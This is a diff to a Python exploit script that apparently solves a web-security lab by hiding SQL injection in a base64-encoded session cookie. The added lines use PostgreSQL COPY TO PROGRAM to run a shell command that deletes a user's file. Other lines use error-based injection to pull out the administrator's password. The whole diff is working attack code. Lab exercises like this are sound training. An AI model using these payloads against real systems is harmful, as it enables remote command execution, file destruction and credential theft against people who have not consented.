@@ -39,8 +39,16 @@ def make_product_template(id_value: str) -> bytes:
     buf += struct.pack(">H", len(id_bytes)) + id_bytes
     return bytes(buf)
 
-# Error-based extraction: CAST the password to INTEGER forces PostgreSQL to
-# include the value in its "invalid input syntax for type integer" error message.
+# Step 1a: delete /home/carlos/morale.txt via PostgreSQL COPY TO PROGRAM (superuser).
+# Multi-statement injection: first SELECT ends cleanly, then COPY runs the shell command.
+rce_injection = "'; COPY (SELECT '') TO PROGRAM 'rm /home/carlos/morale.txt' --"
+rce_payload = make_product_template(rce_injection)
+rce_cookie  = base64.b64encode(rce_payload).decode()
+lab.info("Sending RCE payload to delete morale.txt...")
+lab.get("/", cookies={"session": rce_cookie})  # 500 expected; command runs before error
+
+# Step 1b: extract administrator password via error-based SQL injection.
+# CAST to INTEGER forces PostgreSQL to include the string value in its error message.
 injection = "' AND 1=CAST((SELECT password FROM users WHERE username='administrator') AS INT)--"
 payload = make_product_template(injection)
 cookie  = base64.b64encode(payload).decode()
